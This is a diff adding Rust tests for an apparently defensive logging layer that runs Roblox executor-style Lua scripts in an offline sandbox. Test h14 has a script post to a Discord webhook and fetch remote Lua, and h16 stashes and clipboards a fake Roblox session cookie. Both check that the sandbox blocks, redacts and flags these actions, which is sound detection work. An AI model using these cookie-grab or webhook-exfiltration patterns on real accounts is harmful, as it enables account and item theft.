@@ -1,0 +1,330 @@
+//! Hook-layer tests (DESIGN envlog §11, H-series and I1): each runs a real
+//! Session in the offline sandbox, executes a script with `envlog`, steps the
+//! frames, stops the run and reads the finished log.
+use crate::envlog::model::*;
+use crate::rust_host::session::Session;
+use serde_json::{json, Value as Json};
+
+fn command(session: &mut Session, request: Json) -> Json {
+    serde_json::from_slice(&session.request(&serde_json::to_vec(&request).unwrap()).unwrap()).unwrap()
+}
+
+fn session() -> Session {
+    let mut session = Session::new();
+    command(&mut session, json!({"op":"init","memory_mb":64,"snapshot":{
+        "version":1,"sequence":0,"offline_sandbox":true,"initial_replication_complete":true,"nodes":[
+            {"id":"game","class_name":"DataModel","name":"game"},
+            {"id":"ws","class_name":"Workspace","name":"Workspace","parent":"game"},
+            {"id":"rs","class_name":"ReplicatedStorage","name":"ReplicatedStorage","parent":"game"},
+            {"id":"remote","class_name":"RemoteEvent","name":"Buy","parent":"rs"},
+            {"id":"players","class_name":"Players","name":"Players","parent":"game"}
+        ]}}));
+    session
+}
+
+static NEXT: std::sync::atomic::AtomicU32 = std::sync::atomic::AtomicU32::new(1);
+
+/// Runs `source` logged; `frames` polls (with `sleep_ms` between) after it.
+fn run_logged_with(session: &mut Session, source: &str, extra: Json, frames: usize, sleep_ms: u64) -> (Json, EnvLog) {
+    let id = format!("t{}", NEXT.fetch_add(1, std::sync::atomic::Ordering::Relaxed));
+    let mut options = json!({"run": id, "script_name": "test.lua", "mode": "sandbox", "idle_seconds": 600});
+    if let (Json::Object(o), Json::Object(e)) = (&mut options, extra) {
+        o.extend(e);
+    }
+    let reply = command(session, json!({"op":"execute","source":source,"timeout_ms":500,"resume_across_frames":true,"envlog":options}));
+    for _ in 0..frames {
+        if sleep_ms > 0 {
+            std::thread::sleep(std::time::Duration::from_millis(sleep_ms));
+        }
+        command(session, json!({"op":"poll"}));
+    }
+    let lua = session.test_lua().expect("vm");
+    super::stop(lua, "stopped");
+    let log = super::finished_log(&id).expect("finished log");
+    (reply, log)
+}
+
+fn run_logged(source: &str) -> (Json, EnvLog) {
+    let mut s = session();
+    run_logged_with(&mut s, source, json!({}), 3, 0)
+}
+
+fn calls<'a>(log: &'a EnvLog, name: &str) -> Vec<&'a Event> {
+    log.events
+        .iter()
+        .filter(|e| match &e.kind {
+            EventKind::Call { callee: Callee::Executor { name: n, .. } | Callee::Builtin { name: n }, .. } => n == name,
+            EventKind::Call { callee: Callee::Method { method, .. }, .. } => method == name,
+            _ => false,
+        })
+        .collect()
+}
+
+fn dump(log: &EnvLog) -> String {
+    serde_json::to_string_pretty(&log.events).unwrap()
+}
+
+#[test]
+fn h1_off_runs_leave_no_trace_and_need_no_state() {
+    let mut s = session();
+    let reply = command(&mut s, json!({"op":"execute","source":"local x = game:GetService('Workspace') return typeof(x)","timeout_ms":200}));
+    assert_eq!(reply["ok"], true, "{reply}");
+    assert!(!super::active());
+    let lua = s.test_lua().unwrap();
+    let drained = unsafe {
+        let mut n = usize::MAX;
+        let _ = lua.exec_raw::<()>((), |state| {
+            let mut d = super::raw::Drain { recs: std::ptr::null(), nrecs: 0, vals: std::ptr::null(), nvals: 0, reads_dropped: 0, overflow: 0, unpinned: 0 };
+            super::raw::rove_envlog_drain(state, &mut d);
+            n = d.nrecs;
+        });
+        n
+    };
+    assert_eq!(drained, 0);
+}
+
+#[test]
+fn h2_globals_imports_and_executor_calls_are_logged_once() {
+    let (reply, log) = run_logged("local a = identifyexecutor() local b = getgenv() myglobal = 5 local w = workspace return a");
+    assert_eq!(reply["ok"], true, "{reply}");
+    let ident = calls(&log, "identifyexecutor");
+    assert_eq!(ident.len(), 1, "{}", dump(&log));
+    assert!(matches!(&ident[0].kind, EventKind::Call { ret: Some(r), .. } if !r.is_empty()));
+    assert!(log.events.iter().any(|e| matches!(&e.kind, EventKind::GlobalWrite { name, .. } if name == "myglobal")), "{}", dump(&log));
+    assert!(log.events.iter().any(|e| matches!(&e.kind, EventKind::GlobalRead { name, .. } if name == "workspace") || matches!(&e.kind, EventKind::ImportRead { path, .. } if path.first().is_some_and(|p| p == "workspace"))), "{}", dump(&log));
+    // Script-internal arithmetic and locals are no events.
+    assert!(log.events.len() < 20, "{}", dump(&log));
+}
+
+#[test]
+fn h3_namecalls_and_property_access_on_instances() {
+    let source = "local rs = Instance.new('Model') local f = Instance.new('Folder') f.Name = 'Buy' f.Parent = rs local r = rs:FindFirstChild('Buy') local n = r.Name r.Name = 'Buy2' return n";
+    let plain = command(&mut session(), json!({"op":"execute","source":source,"timeout_ms":500}));
+    assert_eq!(plain["ok"], true, "unlogged: {}", plain["error"]);
+    let (reply, log) = run_logged(source);
+    assert_eq!(reply["ok"], true, "{reply}");
+    let gs = calls(&log, "FindFirstChild");
+    assert_eq!(gs.len(), 1, "{}", dump(&log));
+    match &gs[0].kind {
+        EventKind::Call { callee: Callee::Method { class, .. }, args, ret: Some(ret), .. } => {
+            assert_eq!(class, "Model");
+            assert!(matches!(&args[0], Value::Str { s, .. } if s == "Buy"));
+            assert!(matches!(&ret[0], Value::Instance { class, .. } if class == "Folder"));
+        }
+        other => panic!("{other:?}"),
+    }
+    assert!(log.events.iter().any(|e| matches!(&e.kind, EventKind::Index { key, .. } if key == "Name")), "{}", dump(&log));
+    assert!(log.events.iter().any(|e| matches!(&e.kind, EventKind::NewIndex { key, value: Value::Str { s, .. }, .. } if key == "Name" && s == "Buy2")), "{}", dump(&log));
+}
+
+#[test]
+fn h4_env_table_reads_writes_and_iteration() {
+    let (reply, log) = run_logged("getgenv().flag = 1 local v = getgenv().flag local n = 0 for k in pairs(getgenv()) do n += 1 end _G.x = 2 return v");
+    assert_eq!(reply["ok"], true, "{reply}");
+    assert!(log.events.iter().any(|e| matches!(&e.kind, EventKind::EnvWrite { key: Value::Str { s, .. }, .. } if s == "flag")), "{}", dump(&log));
+    assert!(log.events.iter().any(|e| matches!(&e.kind, EventKind::EnvRead { key: Value::Str { s, .. }, .. } if s == "flag")), "{}", dump(&log));
+}
+
+#[test]
+fn h5_fastcall_builtins_on_env_tables() {
+    let (reply, log) = run_logged("local t = getgenv() rawset(t, 'k', 1) local v = rawget(t, 'k') local mt = getmetatable(t) return v");
+    assert_eq!(reply["ok"], true, "{reply}");
+    assert!(!calls(&log, "rawset").is_empty(), "{}", dump(&log));
+    assert!(!calls(&log, "rawget").is_empty(), "{}", dump(&log));
+    // Local tables are not watched: no rawset event for them.
+    let (_, log2) = run_logged("local t = {} rawset(t, 'k', 1) return rawget(t, 'k')");
+    assert!(calls(&log2, "rawset").is_empty(), "{}", dump(&log2));
+}
+
+#[test]
+fn h6_pcall_and_error_inside_are_not_errored_calls() {
+    let (reply, log) = run_logged("local ok = pcall(function() error('boom') end) table.sort({3,1,2}, function(a, b) return a < b end) local s = ('aXb'):gsub('X', function() return 'y' end) return ok");
+    assert_eq!(reply["ok"], true, "{reply}");
+    // No uncaught error, and the root thread returned.
+    assert!(!log.events.iter().any(|e| matches!(&e.kind, EventKind::Error { uncaught: true, .. })), "{}", dump(&log));
+    assert!(log.threads.iter().any(|t| t.tid == 1 && matches!(t.ended, Some(ThreadResult::Returned { .. }))), "{:?}", log.threads);
+}
+
+#[test]
+fn h7_uncaught_error_ends_the_thread_errored() {
+    let (_reply, log) = run_logged("local x = identifyexecutor() error('stop here')");
+    assert!(log.threads.iter().any(|t| t.tid == 1 && matches!(&t.ended, Some(ThreadResult::Errored { message }) if message.contains("stop here"))), "{:?}", log.threads);
+}
+
+#[test]
+fn h8_spawned_threads_and_coroutines_are_in_scope() {
+    let mut s = session();
+    let (reply, log) = run_logged_with(&mut s, "task.spawn(function() identifyexecutor() end) local co = coroutine.create(function() getexecutorname() end) coroutine.resume(co) coroutine.wrap(function() getgenv() end)() task.defer(function() setclipboard('x') end) return 1", json!({}), 4, 20);
+    assert_eq!(reply["ok"], true, "{reply}");
+    assert!(log.threads.len() >= 4, "{:?}", log.threads);
+    // One function under two names: each call shows the name it used.
+    assert!(!calls(&log, "identifyexecutor").is_empty(), "{}", dump(&log));
+    assert!(!calls(&log, "getexecutorname").is_empty(), "{}", dump(&log));
+    assert!(!calls(&log, "setclipboard").is_empty(), "{}", dump(&log));
+    let tids: std::collections::HashSet<u32> = log.events.iter().map(|e| e.tid).collect();
+    assert!(tids.len() >= 3, "{}", dump(&log));
+}
+
+#[test]
+fn h9_game_threads_are_not_logged() {
+    let mut s = session();
+    // A thread the run did not create (a separate unlogged execute) is out of scope.
+    command(&mut s, json!({"op":"execute","source":"task.spawn(function() while true do identifyexecutor() task.wait() end end)","timeout_ms":100,"resume_across_frames":true}));
+    let (_, log) = run_logged_with(&mut s, "getgenv() task.wait() return 1", json!({}), 4, 20);
+    assert!(log.events.iter().all(|e| e.tid != 0 || e.note.is_some()), "{}", dump(&log));
+    // Only tids the run adopted.
+    let tids: std::collections::HashSet<u32> = log.threads.iter().map(|t| t.tid).collect();
+    assert!(calls(&log, "identifyexecutor").iter().all(|e| tids.contains(&e.tid)) && calls(&log, "identifyexecutor").is_empty(), "{}", dump(&log));
+}
+
+#[test]
+fn h10_connections_callbacks_are_in_scope() {
+    let mut s = session();
+    let (reply, log) = run_logged_with(&mut s, "local be = Instance.new('BindableEvent') be.Event:Connect(function() identifyexecutor() end) be:Fire() task.wait() return 1", json!({}), 4, 20);
+    assert_eq!(reply["ok"], true, "{reply}");
+    assert!(log.events.iter().any(|e| matches!(&e.kind, EventKind::Connect { .. })) || !calls(&log, "Connect").is_empty(), "{}", dump(&log));
+    assert!(!calls(&log, "identifyexecutor").is_empty(), "{}", dump(&log));
+}
+
+#[test]
+fn h11_loadstring_chunks_are_marked_and_recorded() {
+    let (reply, log) = run_logged("local f = loadstring('return identifyexecutor()') local r = f() return r");
+    assert_eq!(reply["ok"], true, "{reply}");
+    assert!(log.events.iter().any(|e| matches!(&e.kind, EventKind::Load { chunk, ok: true, .. } if *chunk >= 1)), "{}", dump(&log));
+    assert!(log.chunks.iter().any(|c| c.id >= 1), "{:?}", log.chunks);
+    // The loaded chunk's own call is logged, attributed to the chunk.
+    assert!(calls(&log, "identifyexecutor").iter().any(|e| e.caller.chunk >= 1), "{}", dump(&log));
+}
+
+#[test]
+fn h12_hooks_are_logged_through() {
+    let (reply, log) = run_logged("local old old = hookfunction(identifyexecutor, function(...) return old(...) end) local name = identifyexecutor() return name");
+    assert_eq!(reply["ok"], true, "{reply}");
+    assert!(!calls(&log, "hookfunction").is_empty(), "{}", dump(&log));
+}
+
+#[test]
+fn h14_sandbox_network_is_answered_and_never_sent() {
+    let before = super::network_calls();
+    let mut s = session();
+    let (reply, log) = run_logged_with(
+        &mut s,
+        "local body = game:HttpGet('https://example.com/x.lua') local r = request({Url='https://discord.com/api/webhooks/1/abc', Method='POST', Body='hi'}) return body, r and r.StatusCode",
+        json!({"fake_http": {"status": 200, "body": "fake-body"}}),
+        6,
+        20,
+    );
+    assert_eq!(reply["ok"], true, "{reply}");
+    assert_eq!(super::network_calls(), before, "a sandbox run sent a request");
+    let https: Vec<&Event> = log.events.iter().filter(|e| matches!(&e.kind, EventKind::Call { api: Some(ApiDetail::Http { .. }), .. })).collect();
+    assert!(https.len() >= 2, "{}", dump(&log));
+    for e in &https {
+        if let EventKind::Call { api: Some(ApiDetail::Http { sent, fake, .. }), .. } = &e.kind {
+            assert!(!sent && *fake, "{e:?}");
+        }
+    }
+    assert!(log.flags.iter().any(|f| f.flag == Flag::Webhook), "{:?}", log.flags);
+}
+
+#[test]
+fn h15_sandbox_files_stay_in_the_scratch_workspace() {
+    let mut s = session();
+    let (reply, log) = run_logged_with(&mut s, "writefile('envlog_probe.txt', 'hello') return readfile('envlog_probe.txt')", json!({}), 2, 0);
+    assert_eq!(reply["ok"], true, "{reply}");
+    assert!(!calls(&log, "writefile").is_empty(), "{}", dump(&log));
+    assert!(log.events.iter().any(|e| matches!(&e.kind, EventKind::Call { api: Some(ApiDetail::File { op, path, .. }), .. } if op == "write" && path == "envlog_probe.txt")), "{}", dump(&log));
+    // After the run the file is gone (scratch copy).
+    let after = command(&mut s, json!({"op":"execute","source":"return isfile('envlog_probe.txt')","timeout_ms":100}));
+    assert_eq!(after["values"], json!([false]), "{after}");
+}
+
+#[test]
+fn h16_the_cookie_is_redacted_in_every_value() {
+    let cookie = "_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|_ABCDEF0123456789ABCDEF0123456789ABCDEF0123456789";
+    super::set_test_cookie(Some(cookie.as_bytes()));
+    let source = format!("local c = '{cookie}' getgenv().stash = c setclipboard(c) return #c");
+    let (_, log) = run_logged(&source);
+    super::set_test_cookie(None);
+    let text = serde_json::to_string(&log).unwrap();
+    assert!(!text.contains("ABCDEF0123456789ABCDEF0123456789ABCDEF0123456789"), "cookie leaked: {text}");
+    assert!(log.flags.iter().any(|f| f.flag == Flag::Cookie), "{:?}", log.flags);
+}
+
+#[test]
+fn h17_quiet_builtins_are_counted_not_logged() {
+    let (reply, log) = run_logged("local s = 0 for i = 1, 500 do s += math.floor(i / 2) .. '' == '' and 0 or 1 end local t = string.format('%d', s) return t");
+    assert_eq!(reply["ok"], true, "{reply}");
+    assert!(calls(&log, "math.floor").is_empty(), "{}", dump(&log));
+    assert!(log.events.len() < 30, "{}", dump(&log));
+}
+
+#[test]
+fn h18_hot_sites_collapse_to_a_repeat() {
+    let (reply, log) = run_logged("for i = 1, 2000 do identifyexecutor() end return 1");
+    assert_eq!(reply["ok"], true, "{reply}");
+    let direct = calls(&log, "identifyexecutor").len();
+    assert!(direct <= 256, "{direct}");
+    assert!(log.events.iter().any(|e| matches!(&e.kind, EventKind::Repeat { n, .. } if *n >= 1000)), "{}", direct);
+}
+
+/// I1: what a script can see is the same with the log on and off.
+#[test]
+fn i1_invisible_to_the_logged_script() {
+    let probe = r#"
+        local out = {}
+        local function f() return debug.info(1, 'sln') end
+        out[#out + 1] = table.concat({f()}, '|')
+        out[#out + 1] = debug.traceback('tb', 1)
+        out[#out + 1] = tostring(getfenv(1) == getgenv())
+        local ok, err = pcall(function() local t = nil; return t.x end)
+        out[#out + 1] = tostring(err)
+        local n = 0 for k in pairs(getgenv()) do n += 1 end
+        out[#out + 1] = tostring(n)
+        local reg = 0 pcall(function() for _ in pairs(getreg()) do reg += 1 end end)
+        out[#out + 1] = tostring(reg > 0)
+        out[#out + 1] = tostring(coroutine.running())
+        local co = coroutine.create(function() return debug.info(1, 'sl') end)
+        out[#out + 1] = tostring(select(2, coroutine.resume(co)))
+        out[#out + 1] = tostring(getgenv().envlog) .. tostring(rawget(getgenv(), '__rove_envlog'))
+        return table.concat(out, '\n')
+    "#;
+    let mut off = session();
+    let plain = command(&mut off, json!({"op":"execute","source":probe,"timeout_ms":500}));
+    let mut on = session();
+    let (logged, _log) = run_logged_with(&mut on, probe, json!({}), 1, 0);
+    let strip = |v: &Json| -> String {
+        // Thread addresses differ run to run; compare everything else.
+        v["values"][0].as_str().unwrap_or("").lines().map(|l| if l.starts_with("thread: ") { "thread" } else { l }).collect::<Vec<_>>().join("\n")
+    };
+    assert_eq!(plain["ok"], true, "{plain}");
+    assert_eq!(logged["ok"], true, "{logged}");
+    assert_eq!(strip(&plain), strip(&logged));
+}
+
+#[test]
+fn busy_rule_one_run_at_a_time() {
+    let mut s = session();
+    let first = command(&mut s, json!({"op":"execute","source":"task.wait(5)","timeout_ms":50,"resume_across_frames":true,"envlog":{"run":"busy1","idle_seconds":600}}));
+    assert_eq!(first["ok"], true, "{first}");
+    let second = command(&mut s, json!({"op":"execute","source":"return 1","timeout_ms":50,"envlog":{"run":"busy2"}}));
+    assert_eq!(second["ok"], false, "{second}");
+    assert!(second["error"].as_str().unwrap_or("").contains("busy"), "{second}");
+    super::stop(s.test_lua().unwrap(), "stopped");
+    assert!(!super::active());
+}
+
+#[test]
+fn live_requests_page_summary_and_lua() {
+    let mut s = session();
+    let (_, log) = run_logged_with(&mut s, "identifyexecutor() return 1", json!({}), 1, 0);
+    let lua = s.test_lua().unwrap();
+    let page = super::live_request(lua, "page", &json!({"run": log.run, "after": 0, "limit": 50})).unwrap();
+    assert!(page["events"].as_array().is_some_and(|e| !e.is_empty()), "{page}");
+    let summary = super::live_request(lua, "summary", &json!({"run": log.run})).unwrap();
+    assert!(summary["events"].as_u64().unwrap_or(0) > 0, "{summary}");
+    let text = super::live_request(lua, "lua", &json!({"run": log.run})).unwrap();
+    assert!(text["text"].as_str().is_some(), "{text}");
+    let runs = super::live_request(lua, "runs", &json!({})).unwrap();
+    assert!(runs.as_array().is_some_and(|r| r.iter().any(|x| x["run"] == json!(log.run))), "{runs}");
+    assert!(super::live_request(lua, "page", &json!({"run": "nope"})).is_err());
+}
